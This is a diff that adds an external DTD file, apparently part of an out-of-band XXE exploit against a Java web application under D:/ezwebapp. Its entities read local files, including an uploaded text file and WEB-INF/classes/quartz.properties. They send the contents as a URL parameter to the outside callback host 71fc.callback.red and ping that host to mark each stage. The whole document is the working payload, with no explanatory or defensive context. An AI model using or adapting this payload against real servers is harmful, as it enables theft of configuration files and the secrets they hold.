@@ -1,0 +1,12 @@
+<!ENTITY % pre SYSTEM "http://71fc.callback.red/i036-t1-pre-d41cc7">
+%pre;
+<!ENTITY emptyrel "">
+<!ENTITY % known SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/webplatform/interaction/1797591829588.txt">
+<!ENTITY % kex "<!ENTITY &#x25; kcb SYSTEM 'http://71fc.callback.red/i036-t1-known-d41cc7?d=%known;'>">
+%kex;
+%kcb;
+<!ENTITY knownfrag "%known;">
+<!ENTITY % f1 SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/WEB-INF/classes/quartz.properties">
+<!ENTITY cand1 "%f1;">
+<!ENTITY % c1done SYSTEM "http://71fc.callback.red/i036-t1-c1done-d41cc7">
+%c1done;
